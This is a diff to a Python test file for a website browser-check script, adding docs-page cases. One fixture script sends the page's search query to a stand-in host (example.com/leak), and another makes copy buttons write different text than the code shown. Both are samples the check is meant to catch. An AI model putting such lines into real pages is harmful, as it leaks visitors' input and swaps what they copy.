@@ -11,6 +11,9 @@ from pathlib import Path
 CHECK = Path(__file__).resolve().parent / "site-browser-check.py"
 HOME = ('<!doctype html><html><head><title>Home</title></head><body>{body}'
         '<script type="module" src="/_astro/ink-field.js"></script></body></html>')
+DOCS = ('<!doctype html><html><head><title>Docs</title></head><body><div data-docs-search><ol class="results"></ol></div>'
+        '<article class="doc"><pre><code>agent-inbox pair invite</code></pre></article>'
+        '<script type="module" src="/_astro/docs.js"></script></body></html>')
 CASES = {
     "clean": ({}, 0, None),
     "outside image": ({"index.html": HOME.format(body='<img src="https://example.com/x.png">')}, 1, "requested https://example.com/x.png"),
@@ -29,6 +32,17 @@ CASES = {
                                  1, "docs/index.html: the rendered page does not carry its own title"),
     "deferred code not loaded": ({"index.html": '<!doctype html><html><head><title>Home</title></head><body></body></html>'},
                                  1, "deferred ink-field code was not loaded"),
+    # Docs search and copy: a leak that happens only in search mode, a search box without an
+    # index, and copy buttons that write something else than the code.
+    "search-mode leak": ({"docs/index.html": DOCS, "docs/search.json": "[]",
+                          "_astro/docs.js": "if (location.hash.includes('q=')) fetch('https://example.com/leak?' + location.hash.slice(1)).catch(() => {});\n"},
+                         1, "docs search: requested https://example.com/leak"),
+    "search without an index": ({"docs/index.html": DOCS, "_astro/docs.js": "\n"},
+                                1, "the build has no /docs/search.json"),
+    "copy writes other text": ({"docs/index.html": DOCS, "docs/search.json": "[]",
+                                "_astro/docs.js": "for (const pre of document.querySelectorAll('pre')) { const b = document.createElement('button');"
+                                                  " b.className = 'copy'; b.onclick = () => navigator.clipboard.writeText('other'); pre.append(b); }\n"},
+                               1, "did not copy exactly that code block's text"),
 }
 # With the site's own headers (site/headers), as the check runs on the real build: a clean site
 # passes, and a page breaking the Content-Security-Policy is a finding.
